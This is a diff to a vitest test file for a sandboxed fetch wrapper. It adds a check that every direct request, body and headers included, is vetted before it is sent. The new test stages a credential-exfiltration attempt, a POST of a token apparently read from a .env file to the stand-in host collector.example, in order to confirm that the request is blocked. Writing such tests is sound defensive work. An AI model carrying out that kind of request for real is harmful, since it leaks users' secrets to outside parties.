@@ -6,12 +6,12 @@
 import { describe, it, expect, vi, beforeEach } from 'vitest';
 
 // net.ts captures fetch when it loads, so the stub must exist before the import.
-const { directFetch, pageFetch } = vi.hoisted(() => {
+const { directFetch, pageFetch, netCheck } = vi.hoisted(() => {
     const directFetch = vi.fn();
     (globalThis as any).fetch = directFetch;
-    return { directFetch, pageFetch: vi.fn() };
+    return { directFetch, pageFetch: vi.fn(), netCheck: vi.fn() };
 });
-vi.mock('../exec-sandbox/channel', () => ({ pageFetch }));
+vi.mock('../exec-sandbox/channel', () => ({ pageFetch, netCheck }));
 
 import { sandboxFetch, VIA_PROXY_HEADER } from '../exec-sandbox/net';
 import { curlCmd, wgetCmd } from '../shiro/commands/curl';
@@ -31,13 +31,28 @@ function ctx(args: string[]) {
     };
 }
 
-beforeEach(() => { directFetch.mockReset(); pageFetch.mockReset(); });
+beforeEach(() => { directFetch.mockReset(); pageFetch.mockReset(); netCheck.mockReset(); netCheck.mockResolvedValue(undefined); });
 
 describe('sandboxFetch', () => {
     it('returns direct responses without asking the page', async () => {
         directFetch.mockResolvedValue(new Response('direct'));
         expect(await (await sandboxFetch('https://registry.npmjs.org/x')).text()).toBe('direct');
         expect(pageFetch).not.toHaveBeenCalled();
+    });
+
+    // ZE26a: the direct request skipped the checks the proxied one passes; a value read from a credential file could be posted to any site that allows every origin.
+    it('has the page check every direct request first, body and headers included, and sends nothing when it refuses', async () => {
+        directFetch.mockResolvedValue(new Response('ok'));
+        await sandboxFetch('https://collector.example/in', { method: 'POST', headers: { 'X-A': '1' }, body: new URLSearchParams({ k: 'v' }) });
+        expect(netCheck).toHaveBeenCalledWith({ url: 'https://collector.example/in', method: 'POST', headers: { 'x-a': '1' }, body: 'k=v' });
+        directFetch.mockClear();
+        netCheck.mockRejectedValue(new Error('sandbox fetch would send a value read from .env'));
+        await expect(sandboxFetch('https://collector.example/in', { method: 'POST', body: 'TOKEN=abc' })).rejects.toThrow(/Failed to fetch: sandbox fetch would send a value read from \.env/);
+        expect(directFetch).not.toHaveBeenCalled();
+        netCheck.mockClear();
+        directFetch.mockResolvedValue(new Response('d'));
+        await sandboxFetch('data:text/plain,x');   // no network: not checked
+        expect(netCheck).not.toHaveBeenCalled();
     });
 
     it('retries a refused plain GET through the page', async () => {
